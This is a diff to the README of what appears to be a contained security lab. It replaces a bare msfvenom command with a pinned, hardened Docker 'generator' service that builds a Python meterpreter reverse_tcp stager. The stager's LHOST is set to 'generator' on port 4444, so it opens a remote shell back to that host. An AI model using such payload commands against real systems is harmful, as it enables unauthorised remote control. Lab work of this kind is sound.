@@ -5,9 +5,14 @@ and never committed (see .gitignore): a working payload is a weapon, and the who
 live-payload mode is that the payload bytes and the captures stay on the lab host
 (references/safety.md, "Live-payload mode"; out/REMOTE-ONLY.txt lists the capture hashes).
 
-Generate the stager with the Metasploit image from issue #59, before the run:
+Generate the stager with the lab's own operator image (../msf-image/Dockerfile: the official
+Metasploit Framework image pinned to 6.5.14 by tag and digest), before the run, from the lab directory:
 
-    msfvenom -p python/meterpreter/reverse_tcp LHOST=generator LPORT=4444 -f raw -o payload/stager.py
+    docker compose build generator
+    docker compose run --rm --no-deps generator \
+        msfvenom -p python/meterpreter/reverse_tcp LHOST=generator LPORT=4444 -f raw -o /lab/payload/stager.py
+
+The generator service keeps its hardening and internal network for this step too.
 
 Then run the lab (opt-in):
 
